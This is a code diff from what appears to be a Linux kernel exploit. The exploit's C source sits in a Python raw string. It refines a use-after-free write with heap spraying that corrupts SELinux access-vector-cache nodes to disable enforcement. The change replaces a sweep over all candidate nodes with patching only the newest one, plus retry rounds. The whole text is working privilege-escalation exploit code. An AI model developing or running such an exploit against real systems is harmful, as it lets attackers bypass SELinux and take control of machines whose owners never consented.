@@ -744,28 +744,28 @@ AVC_PARENT = r'''    int avc_ok = 0;
             printf("[-] avc: no candidate node\n");
             break;
         }
-        /* Apply the permissive flag to every candidate node in one
-         * sweep, then test setenforce once.  With file:write and
-         * security:setenforce both allocated in the window, this hits
-         * the right node regardless of ordering. */
+        /* Pick the newest candidate (last allocated): security:setenforce
+         * is checked after file:write, so the newest avc_node is the one
+         * we need.  Patch only it to avoid touching a file:write node
+         * that may carry extended permissions (xp_node).  Retry up to 4
+         * rounds (fresh B trigger) if the newest is not setenforce. */
         {
             int rep_n = (int)(rb.ncand > 8 ? 8 : rb.ncand);
+            int ci = rep_n - 1;
 
-            for (int ci = 0; ci < rep_n; ci++) {
-                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
-                                       spread_ms);
-                spray_drain();
-                usleep(20000);
-            }
+            (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);
+            spray_drain();
+            usleep(30000);
             if (write(go, "R", 1) != 1)
                 break;
             if (read_full(st, &enf, sizeof(enf)) != 0)
                 break;
-            printf("[*] avc: all-cand (%d) sweep enforce=%u\n",
-                   rep_n, enf);
+            printf("[*] avc: newest-cand[%d] enforce=%u\n", ci, enf);
             if (enf == 0)
                 avc_ok = 1;
         }
+        if (!avc_ok)
+            continue;
         break;
     }
     if (!avc_ok) {
